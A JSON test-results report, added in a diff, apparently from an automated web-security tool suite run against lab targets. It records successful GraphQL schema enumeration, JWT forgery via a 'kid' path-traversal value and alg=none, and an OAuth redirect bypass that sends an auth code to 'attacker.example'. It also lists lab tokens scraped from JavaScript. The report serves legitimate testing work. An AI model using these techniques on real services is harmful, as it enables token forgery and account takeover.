@@ -1,0 +1,85 @@
+{
+    "stage":  "P12A",
+    "generated_at":  "2026-12-09T17:53:04.7850392+08:00",
+    "root":  "D:\\projects\\AIAS",
+    "results":  [
+                    {
+                        "stage":  "P12A",
+                        "id":  "P12A-01",
+                        "title":  "新工具注册（schema + handler + manifest）",
+                        "level":  "L1",
+                        "kind":  "cmd",
+                        "status":  "PASS",
+                        "detail":  "",
+                        "exit":  0,
+                        "command":  "docker exec -w /app -e PYTHONPATH=/app aias-ai python scripts/e2e/verify_p12a_lab.py --only P12A-01",
+                        "output_tail":  "[PASS] P12A-01 5 个工具 schema 齐全且 handler 对齐 -\u003e [\u0027graphql_schema_dump\u0027, \u0027jwt_inspect\u0027, \u0027jwt_forge\u0027, \u0027oauth_flow_map\u0027, \u0027js_api_extract\u0027]\r\nevidence: /tmp/p12a-lab-P12A-01.json\r\nsummary: PASS=1 FAIL=0 kill_rate=0/4\r\n"
+                    },
+                    {
+                        "stage":  "P12A",
+                        "id":  "P12A-02",
+                        "title":  "GraphQL schema dump 靶场（a 开 / b 半盲）",
+                        "level":  "L4",
+                        "kind":  "cmd",
+                        "status":  "PASS",
+                        "detail":  "",
+                        "exit":  0,
+                        "command":  "docker exec -w /app -e PYTHONPATH=/app -e ALLOW_INTERNAL_TARGETS=1 aias-ai python scripts/e2e/verify_p12a_lab.py --only P12A-02",
+                        "output_tail":  "[PASS] P12A-02 variant=a introspection 开启 -\u003e {\u0027types\u0027: 6, \u0027queries\u0027: 3}\r\n[PASS] P12A-02 variant=a 发现隐藏字段 flag_graphql -\u003e {\u0027reason\u0027: \u0027introspection 开启：HTTP 200 返回 6 个类型、3 个 query、0 个 mutation；判据：data.__schema.types 非空即视为 introspection 真实开启\u0027}\r\n[PASS] P12A-02 variant=b introspection 关闭 -\u003e {\u0027reason\u0027: \"introspection 关闭（errors=[\u0027introspection disabled\u0027]）；__type 半盲探测成功：仅凭 Query 字段枚举得到 3 个字段：属于半盲泄漏，仍可逐字段枚举 schema\"}\r\n[PASS] P12A-02 variant=b 仍能通过 __type 半盲探测 -\u003e {\u0027types\u0027: 0}\r\n[PASS] P12A-02 靶场 flag 可取（对照） -\u003e flag{graphql_introspecti\r\nevidence: /tmp/p12a-lab-P12A-02.json\r\nsummary: PASS=5 FAIL=0 kill_rate=1/4\r\n"
+                    },
+                    {
+                        "stage":  "P12A",
+                        "id":  "P12A-03",
+                        "title":  "JWT 结构/伪造靶场（kid 遍历重签 + alg=none）",
+                        "level":  "L4",
+                        "kind":  "cmd",
+                        "status":  "PASS",
+                        "detail":  "",
+                        "exit":  0,
+                        "command":  "docker exec -w /app -e PYTHONPATH=/app -e ALLOW_INTERNAL_TARGETS=1 aias-ai python scripts/e2e/verify_p12a_lab.py --only P12A-03",
+                        "output_tail":  "[PASS] P12A-03 variant=a 识别 kid 目录遍历 -\u003e {\u0027kid\u0027: \u0027../../jwks/../secret\u0027}\r\n[PASS] P12A-03 variant=a kid 遍历 → 重签 → /jwt/admin 通过 -\u003e {\u0027status\u0027: 200, \u0027secret_len\u0027: 60, \u0027via\u0027: \u0027{\"flag\":\"flag{jwt_admin_09c38c8c1077a82a}\",\"subject\":\"admin\",\"role\":\"admin\",\"via\":\"signature verifie\u0027}\r\n[PASS] P12A-03 variant=b alg=none 伪造 → /jwt/admin 通过 -\u003e {\u0027status\u0027: 200, \u0027via\u0027: \u0027{\"flag\":\"flag{jwt_admin_09c38c8c1077a82a}\",\"subject\":\"admin\",\"role\":\"admin\",\"via\":\"accepted alg=none\u0027}\r\n[PASS] P12A-03 jwt_inspect 对 alg=none 有自己的判定 -\u003e {\u0027verdict\u0027: \u0027confirmed\u0027, \u0027reason\u0027: \"header.alg=\u0027none\u0027 且签名段为空：token 未签名，claims 可任意改写；服务端只要不强制算法白名单就会接受（用 jwt_forge 产出后重放验证）\"}\r\nevidence: /tmp/p12a-lab-P12A-03.json\r\nsummary: PASS=4 FAIL=0 kill_rate=1/4\r\n"
+                    },
+                    {
+                        "stage":  "P12A",
+                        "id":  "P12A-04",
+                        "title":  "OAuth 流程映射靶场（前缀绕过 + 全开放）",
+                        "level":  "L4",
+                        "kind":  "cmd",
+                        "status":  "PASS",
+                        "detail":  "",
+                        "exit":  0,
+                        "command":  "docker exec -w /app -e PYTHONPATH=/app -e ALLOW_INTERNAL_TARGETS=1 aias-ai python scripts/e2e/verify_p12a_lab.py --only P12A-04",
+                        "output_tail":  "[PASS] P12A-04 variant=a 判定 redirect_uri 可绕过 -\u003e {\u0027verdict\u0027: \u0027prefix_bypass\u0027}\r\n[PASS] P12A-04 variant=a 实际 302 到 Evil 域并带 code -\u003e {\u0027status\u0027: 302, \u0027code\u0027: \u0027flag{oauth_redirect_62d1\u0027}\r\n[PASS] P12A-04 variant=b 判定 redirect 完全开放 -\u003e {\u0027verdict\u0027: \u0027open\u0027}\r\n[PASS] P12A-04 variant=b 302 到任意域 -\u003e {\u0027status\u0027: 302, \u0027location\u0027: \u0027https://attacker.example/cb?code=flag%7Boauth_redirect_62d14\u0027}\r\nevidence: /tmp/p12a-lab-P12A-04.json\r\nsummary: PASS=4 FAIL=0 kill_rate=1/4\r\n"
+                    },
+                    {
+                        "stage":  "P12A",
+                        "id":  "P12A-05",
+                        "title":  "变体靶场首杀率记录（4/4 flag 全部落入工具判定）",
+                        "level":  "L4",
+                        "kind":  "cmd",
+                        "status":  "PASS",
+                        "detail":  "",
+                        "exit":  0,
+                        "command":  "docker exec -w /app -e PYTHONPATH=/app -e ALLOW_INTERNAL_TARGETS=1 aias-ai python scripts/e2e/verify_p12a_lab.py",
+                        "output_tail":  "[PASS] P12A-01 5 个工具 schema 齐全且 handler 对齐 -\u003e [\u0027graphql_schema_dump\u0027, \u0027jwt_inspect\u0027, \u0027jwt_forge\u0027, \u0027oauth_flow_map\u0027, \u0027js_api_extract\u0027]\r\n[PASS] P12A-02 variant=a introspection 开启 -\u003e {\u0027types\u0027: 6, \u0027queries\u0027: 3}\r\n[PASS] P12A-02 variant=a 发现隐藏字段 flag_graphql -\u003e {\u0027reason\u0027: \u0027introspection 开启：HTTP 200 返回 6 个类型、3 个 query、0 个 mutation；判据：data.__schema.types 非空即视为 introspection 真实开启\u0027}\r\n[PASS] P12A-02 variant=b introspection 关闭 -\u003e {\u0027reason\u0027: \"introspection 关闭（errors=[\u0027introspection disabled\u0027]）；__type 半盲探测成功：仅凭 Query 字段枚举得到 3 个字段：属于半盲泄漏，仍可逐字段枚举 schema\"}\r\n[PASS] P12A-02 variant=b 仍能通过 __type 半盲探测 -\u003e {\u0027types\u0027: 0}\r\n[PASS] P12A-02 靶场 flag 可取（对照） -\u003e flag{graphql_introspecti\r\n[PASS] P12A-03 variant=a 识别 kid 目录遍历 -\u003e {\u0027kid\u0027: \u0027../../jwks/../secret\u0027}\r\n[PASS] P12A-03 variant=a kid 遍历 → 重签 → /jwt/admin 通过 -\u003e {\u0027status\u0027: 200, \u0027secret_len\u0027: 60, \u0027via\u0027: \u0027{\"flag\":\"flag{jwt_admin_09c38c8c1077a82a}\",\"subject\":\"admin\",\"role\":\"admin\",\"via\":\"signature verifie\u0027}\r\n[PASS] P12A-03 variant=b alg=none 伪造 → /jwt/admin 通过 -\u003e {\u0027status\u0027: 200, \u0027via\u0027: \u0027{\"flag\":\"flag{jwt_admin_09c38c8c1077a82a}\",\"subject\":\"admin\",\"role\":\"admin\",\"via\":\"accepted alg=none\u0027}\r\n[PASS] P12A-03 jwt_inspect 对 alg=none 有自己的判定 -\u003e {\u0027verdict\u0027: \u0027confirmed\u0027, \u0027reason\u0027: \"header.alg=\u0027none\u0027 且签名段为空：token 未签名，claims 可任意改写；服务端只要不强制算法白名单就会接受（用 jwt_forge 产出后重放验证）\"}\r\n[PASS] P12A-04 variant=a 判定 redirect_uri 可绕过 -\u003e {\u0027verdict\u0027: \u0027prefix_bypass\u0027}\r\n[PASS] P12A-04 variant=a 实际 302 到 Evil 域并带 code -\u003e {\u0027status\u0027: 302, \u0027code\u0027: \u0027flag{oauth_redirect_62d1\u0027}\r\n[PASS] P12A-04 variant=b 判定 redirect 完全开放 -\u003e {\u0027verdict\u0027: \u0027open\u0027}\r\n[PASS] P12A-04 variant=b 302 到任意域 -\u003e {\u0027status\u0027: 302, \u0027location\u0027: \u0027https://attacker.example/cb?code=flag%7Boauth_redirect_62d14\u0027}\r\n[PASS] P12A-05 从 JS 提取到隐藏 API 路径 -\u003e {\u0027endpoints\u0027: [\u0027/api/v1\u0027, \u0027/api/v1/internal/debug\u0027], \u0027hidden\u0027: [\u0027/api/v1/internal/debug\u0027]}\r\n[PASS] P12A-05 从 JS 提取到硬编码 token 候选 -\u003e {\u0027secrets\u0027: [\u0027sk-lab-2b04e7b5c8c0d502\u0027, \u0027sk-lab-00200593b869019d\u0027]}\r\n[PASS] P12A-05 用提取到的 token 取到隐藏 API flag -\u003e {\u0027token\u0027: \u0027sk-lab-00200593b\u0027, \u0027flag\u0027: \u0027flag{js_hidden_api_d963b\u0027}\r\nevidence: /tmp/p12a-lab-all.json\r\nsummary: PASS=17 FAIL=0 kill_rate=4/4\r\n"
+                    },
+                    {
+                        "stage":  "P12A",
+                        "id":  "P12A-06",
+                        "title":  "负向对照：健康目标必须 refuted / strict / 401（防背答案）",
+                        "level":  "L4",
+                        "kind":  "cmd",
+                        "status":  "PASS",
+                        "detail":  "",
+                        "exit":  0,
+                        "command":  "docker exec -w /app -e PYTHONPATH=/app -e ALLOW_INTERNAL_TARGETS=1 aias-ai python scripts/e2e/audit_negative_controls.py",
+                        "output_tail":  "[PASS] [NEG-1] 负向1 非 GraphQL 端点 → introspection_enabled=False -\u003e {\u0027reason\u0027: \u0027introspection 关闭（data.__schema 缺失）；__type 半盲探测失败（无 data.__type）：introspection 与字段枚举都被禁：只能靠报错/词表猜测字段\u0027}\r\n[PASS] [NEG-2] 负向2 严格 redirect 校验 → verdict=strict -\u003e {\u0027verdict\u0027: \u0027strict\u0027, \u0027reason\u0027: \u0027authorize 参数 3 个（client_id, redirect_uri, state）；redirect 严格性=strict：原值跳转成功而改写变体全部被拒：redirect_uri 精确\u0027}\r\n[PASS] [NEG-3] 负向3 合规 JWT → weak_hmac/alg_none=refuted，kid_traversal=不适用 -\u003e {\u0027weak_hmac\u0027: \u0027refuted\u0027, \u0027kid_traversal\u0027: \u0027unknown\u0027, \u0027alg_none\u0027: \u0027refuted\u0027, \u0027kid_reason\u0027: \u0027header 无 kid：kid 路径穿越不适用（可用 jwt_forge 注入 kid 后再探测）\u0027}\r\n[PASS] [NEG-4] 负向4 错误密钥伪造 → 靶场 401（不是谁都能过） -\u003e {\u0027status\u0027: 401}\r\n{\"summary\": {\"pass\": 4, \"fail\": 0}}\r\nsummary: PASS=4 FAIL=0\r\n"
+                    }
+                ],
+    "summary":  {
+                    "pass":  6,
+                    "fail":  0,
+                    "todo":  0,
+                    "manual":  0
+                }
+}
